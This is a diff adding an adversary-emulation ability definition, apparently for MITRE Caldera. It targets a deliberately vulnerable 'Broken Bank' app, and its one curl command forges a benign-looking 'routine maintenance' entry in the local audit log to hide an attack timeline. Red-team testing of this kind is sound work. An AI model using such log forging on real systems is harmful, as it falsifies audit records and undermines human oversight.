@@ -1,0 +1,54 @@
+﻿{
+    "ability_id":  "81e6b77a-950e-4a21-8f91-63e5dde4cfa8",
+    "tactic":  "defense-evasion",
+    "technique_name":  "Indicator Removal",
+    "technique_id":  "T1070",
+    "name":  "BB-LogForge",
+    "description":  "Inject forged log entries to cover attack timeline in audit logs [Ability created for Broken Bank]",
+    "executors":  [
+                      {
+                          "name":  "sh",
+                          "platform":  "linux",
+                          "command":  "curl -s \u0027http://localhost:8888/log/INFO:%20Routine%20maintenance%20completed%20successfully%20by%20admin%20127.0.0.1\u0027",
+                          "code":  null,
+                          "language":  null,
+                          "build_target":  null,
+                          "payloads":  [
+
+                                       ],
+                          "uploads":  [
+
+                                      ],
+                          "timeout":  60,
+                          "parsers":  [
+
+                                      ],
+                          "cleanup":  [
+
+                                      ],
+                          "variations":  [
+
+                                         ],
+                          "additional_info":  {
+
+                                              }
+                      }
+                  ],
+    "requirements":  [
+
+                     ],
+    "privilege":  "",
+    "repeatable":  false,
+    "buckets":  [
+                    "defense-evasion"
+                ],
+    "additional_info":  {
+
+                        },
+    "access":  {
+
+               },
+    "singleton":  false,
+    "plugin":  "",
+    "delete_payload":  true
+}
